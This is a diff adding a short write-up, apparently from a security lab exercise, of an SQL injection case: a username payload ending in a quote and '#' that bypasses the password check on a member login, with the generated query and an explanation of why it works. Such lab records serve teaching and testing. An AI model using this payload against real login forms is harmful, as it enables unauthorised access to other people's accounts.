@@ -1,0 +1,19 @@
+
+SQL Injection - Case 1
+
+Purpose:
+Display Selva's member profile without knowing the password.
+
+Username Payload:
+Selva' #
+
+Password:
+anything123
+
+Result:
+Successful. The SQL injection bypassed the password check and displayed Selva's member profile.
+
+Generated SQL Query:
+SELECT * FROM memberPW WHERE UserName = 'Selva' #' AND PassWord = SHA1('anything123')
+
+The # character comments out the rest of the SQL query, including the password condition.
